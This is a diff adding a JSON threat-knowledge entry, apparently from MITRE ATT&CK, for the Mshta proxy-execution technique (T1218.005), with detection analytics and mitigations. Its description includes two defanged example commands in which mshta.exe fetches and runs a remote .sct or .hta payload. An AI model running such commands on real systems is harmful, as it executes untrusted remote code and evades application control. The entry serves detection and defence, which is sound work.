@@ -1,0 +1,58 @@
+{
+ "description": "Adversaries may abuse mshta.exe to proxy execution of malicious .hta files and Javascript or VBScript through a trusted Windows utility. There are several examples of different types of threats leveraging mshta.exe during initial compromise and for execution of code.(Citation: Cylance Dust Storm)(Citation: Red Canary HTA Abuse Part Deux)(Citation: FireEye Attacks Leveraging HTA)(Citation: Airbus Security Kovter Analysis)(Citation: FireEye FIN7 April 2017) \n\nMshta.exe is a utility that executes Microsoft HTML Applications (HTA) files.(Citation: Wikipedia HTML Application) HTAs are standalone applications that execute using the same models and technologies of Internet Explorer, but outside of the browser.(Citation: MSDN HTML Applications)\n\nFiles may be executed by mshta.exe through an inline script: <code>mshta vbscript:Close(Execute(\"GetObject(\"\"script:https[:]//webserver/payload[.]sct\"\")\"))</code>\n\nThey may also be executed directly from URLs: <code>mshta http[:]//webserver/payload[.]hta</code>\n\nMshta.exe can be used to bypass application control solutions that do not account for its potential use. Since mshta.exe executes outside of the Internet Explorer's security context, it also bypasses browser security settings.(Citation: LOLBAS Mshta)",
+ "detection": {
+  "analytics": [
+   {
+    "description": "Detection of mshta.exe execution where command-line arguments reference remote or local HTA/script content (VBScript/JScript) followed by subsequent file creation, network retrieval, or process spawning that indicates payload execution outside standard Internet Explorer security context. Correlation includes parent process lineage, command-line inspection, and network connection creation to untrusted or anomalous endpoints.",
+    "evidence": [
+     {
+      "channel": "EventCode=11",
+      "component": "File Creation",
+      "component_id": "file-creation",
+      "source_name": "WinEventLog:Sysmon"
+     },
+     {
+      "channel": "EventCode=3, 22",
+      "component": "Network Connection Creation",
+      "component_id": "network-connection-creation",
+      "source_name": "WinEventLog:Sysmon"
+     },
+     {
+      "channel": "EventCode=4688",
+      "component": "Process Creation",
+      "component_id": "process-creation",
+      "source_name": "WinEventLog:Security"
+     }
+    ],
+    "id": "AN1397",
+    "platforms": [
+     "Windows"
+    ]
+   }
+  ],
+  "name": "Detecting Mshta-based Proxy Execution via Suspicious HTA or Script Invocation",
+  "strategy_id": "DET0506"
+ },
+ "id": "T1218.005",
+ "mitigations": [
+  {
+   "description": "Use application control configured to block execution of <code>mshta.exe</code> if it is not required for a given system or network to prevent potential misuse by adversaries. For example, in Windows 10 and Windows Server 2016 and above, Windows Defender Application Control (WDAC) policy rules may be applied to block the <code>mshta.exe</code> application and to prevent abuse.(Citation: Microsoft WDAC)",
+   "id": "M1038",
+   "name": "Execution Prevention"
+  },
+  {
+   "description": "Mshta.exe may not be necessary within a given environment since its functionality is tied to older versions of Internet Explorer that have reached end of life.",
+   "id": "M1042",
+   "name": "Disable or Remove Feature or Program"
+  }
+ ],
+ "name": "Mshta",
+ "parent": "T1218",
+ "platforms": [
+  "Windows"
+ ],
+ "subtechniques": [],
+ "tactics": [
+  "stealth"
+ ]
+}
